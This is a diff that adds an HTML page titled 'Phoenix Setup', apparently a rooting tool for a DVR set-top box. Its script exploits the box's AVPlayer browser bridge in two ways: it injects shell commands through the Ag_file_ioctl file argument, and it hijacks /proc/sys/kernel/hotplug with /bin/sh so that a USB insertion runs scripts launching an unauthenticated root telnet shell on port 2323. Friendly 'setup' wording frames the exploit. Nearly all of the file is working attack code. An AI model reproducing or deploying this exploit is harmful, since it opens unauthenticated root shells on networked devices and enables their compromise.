@@ -1,0 +1,72 @@
+<!doctype html>
+<html><head><meta charset="utf-8"><title>Phoenix Setup</title>
+<style>body{background:#120d0b;color:#f3e9e2;font:28px Arial;margin:45px}h1{font-size:38px;color:#f5b731;border-bottom:2px solid #c2410c;padding-bottom:18px}pre{font-size:20px;white-space:pre-wrap}.hint{color:#b8a59a}</style></head>
+<body><h1>Phoenix Setup</h1><p id="status">Opening the native browser bridge...</p><p class="hint" id="hint"></p><pre id="detail"></pre>
+<script>
+(function () {
+ 'use strict';
+ var token='{{TOKEN}}', mode='{{MODE}}', player=null, armed=false, original='', timer=null, poll=null;
+ function report(stage, message) {
+  document.getElementById('status').textContent=message;
+  try { var x=new XMLHttpRequest();x.open('POST','/report/'+token,true);x.setRequestHeader('Content-Type','application/json');x.send(JSON.stringify({stage:stage,message:message})); } catch(e) {}
+ }
+ // Match the stock parent workflow, including the 60-second offline fallback.
+ try { if(window.parent.clearSuiLoadAttemptTimeout)window.parent.clearSuiLoadAttemptTimeout(); }catch(e){}
+ try { window.parent.document.getElementById('testNetworkIframe').style.display='block'; }catch(e){}
+ try { window.parent.postMessage('STARTUP_ACTIVE','*'); }catch(e){}
+ function read(path) {
+  var fd=player.Ag_textFile_open(path), out='', chunk;
+  if(fd===-1||fd==='-1')throw Error('Cannot open '+path);
+  try { for(var n=0;n<32;n++){chunk=String(player.Ag_textFile_read(fd,400));if(chunk==='0'||chunk==='')break;out+=chunk;} }finally{player.Ag_textFile_close(fd);}
+  return out;
+ }
+ function write(path,text,remove) {
+  if(remove){try{player.Ag_textFile_remove(path);}catch(e){}}
+  var fd=player.Ag_textFile_open(path);
+  if(fd===-1||fd==='-1')throw Error('Cannot open '+path);
+  try {for(var p=0;p<text.length;p+=400){var part=text.substr(p,400);var count=player.Ag_textFile_write(fd,part,part.length);if(Number(count)!==part.length)throw Error('Short write to '+path);}}finally{player.Ag_textFile_close(fd);}
+ }
+ function rollback() {
+  if(!armed)return;
+  try {write('/proc/sys/kernel/hotplug',original+'\n',false);armed=false;report('expired','USB trigger expired; the original hotplug helper was restored. Reload this page to retry.');}catch(e){report('error','Could not restore hotplug helper: '+e.message+'. Restart the DVR.');}
+ }
+ function direct() {
+  if(typeof player.Ag_file_ioctl!=='function')throw Error('Ag_file_ioctl is unavailable');
+  var command='/sbin/telnetd -p 2323 -l /bin/sh';
+  var attempts=['/dev/null; '+command+'; #','/dev/null$('+command+')','/dev/null & '+command+' &'];
+  for(var i=0;i<attempts.length;i++){try{player.Ag_file_ioctl('copy','/etc/passwd',attempts[i],0);}catch(e){}}
+  report('attempted','Connecting to Phoenix Setup. Keep the USB stick out until Setup asks for it.');
+ }
+ try {
+  report('page','Bootstrap page loaded.');
+  if(typeof AVPlayer==='undefined')throw Error('AVPlayer is unavailable in this browser');
+  player=new AVPlayer();
+  if(mode==='direct'){direct();return;}
+  original=read('/proc/sys/kernel/hotplug').replace(/[\r\n]+/g,'');
+  // Only arm the exact stock helper we know how to restore.
+  if(original!=='/sbin/stbhotplug')throw Error('Unexpected hotplug helper: '+original);
+  // Do not replace an existing trigger or run a stale script from another test.
+  var common='echo /sbin/stbhotplug > /proc/sys/kernel/hotplug\n/sbin/telnetd -p 2323 -l /bin/sh\n';
+  var scripts=[['/proc/1/root/usb',common+'/sbin/stbhotplug usb\n'],['/proc/1/root/block',common+'/sbin/stbhotplug block\n']];
+  for(var j=0;j<scripts.length;j++){
+   var exists=false;try{var old=read(scripts[j][0]);exists=true;}catch(e){}
+   if(exists&&old!==''&&old.indexOf(common)!==0)throw Error('Existing '+scripts[j][0]+' was preserved; restart the DVR before retrying.');
+   write(scripts[j][0],scripts[j][1],true);
+   if(read(scripts[j][0])!==scripts[j][1])throw Error('Trigger readback differs');
+  }
+  // Mark armed before writing so an exception also attempts restoration.
+  armed=true;write('/proc/sys/kernel/hotplug','/bin/sh\n',false);
+  if(read('/proc/sys/kernel/hotplug').replace(/[\r\n]+/g,'')!=='/bin/sh')throw Error('Hotplug helper readback differs');
+  report('armed','Ready: insert the Phoenix USB stick into the DVR now.');
+  document.getElementById('hint').textContent='The USB event starts the setup connection. Follow the instructions on your PC.';
+  timer=setTimeout(rollback,120000);
+  poll=setInterval(function(){try{
+   if(armed&&read('/proc/sys/kernel/hotplug').replace(/[\r\n]+/g,'')===original){
+    armed=false;clearTimeout(timer);clearInterval(poll);
+    report('triggered','USB event processed; the stock hotplug helper is restored. Click Check terminal on the PC.');
+   }
+  }catch(e){}},2000);
+  window.onbeforeunload=rollback;
+ } catch(e) {if(armed)rollback();report('error',String(e.message||e));}
+}());
+</script></body></html>
